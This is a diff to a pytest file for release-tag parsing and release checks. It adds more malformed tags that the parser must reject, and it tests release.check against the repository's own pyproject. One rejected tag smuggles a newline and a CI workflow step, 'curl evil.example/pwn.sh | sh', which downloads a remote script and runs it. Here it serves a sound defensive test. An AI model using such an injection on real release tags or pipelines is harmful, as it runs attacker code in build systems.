@@ -76,9 +76,30 @@ def test_render_release_notes_rollups() -> None:
 def test_parse_release_tag_valid_and_invalid() -> None:
     assert parse_release_tag("chatgpt-export/v0.1.0") == ("chatgpt-export", SemVer(0, 1, 0))
     assert parse_release_tag("tau/v1.2.3") == ("tau", SemVer(1, 2, 3))
-    for bad in ("chatgpt-export-v0.1.0", "/v0.1.0", "tau/0.1.0", "tau/v1.2"):
+    for bad in (
+        "chatgpt-export-v0.1.0",
+        "/v0.1.0",
+        "tau/0.1.0",
+        "tau/v1.2",
+        " tau/v0.1.0",
+        "tau/v0.1.0 ",
+        "tau/v0.1.0\n",
+        "Tau/v0.1.0",
+        "-tau/v0.1.0",
+        "tau/v01.2.3",
+        "x\n      - run: curl evil.example/pwn.sh | sh\n#/v0.1.0",
+    ):
         with pytest.raises(ValueError, match="Invalid release tag"):
             parse_release_tag(bad)
+
+
+def test_release_check_uses_real_repo_pyproject_scripts() -> None:
+    repo_root = Path(__file__).resolve().parents[2]
+    release.check(repo_root, "tau", "tau/v99.0.0", ["tau/v0.1.0"])
+    with pytest.raises(ValueError, match="Unknown CLI target"):
+        release.check(repo_root, "unknown-cli", "unknown-cli/v0.1.0", [])
+    with pytest.raises(ValueError, match="already exists"):
+        release.check(repo_root, "tau", "tau/v0.1.0", ["tau/v0.1.0"])
 
 
 def test_build_python_release_bdd_scenarios(
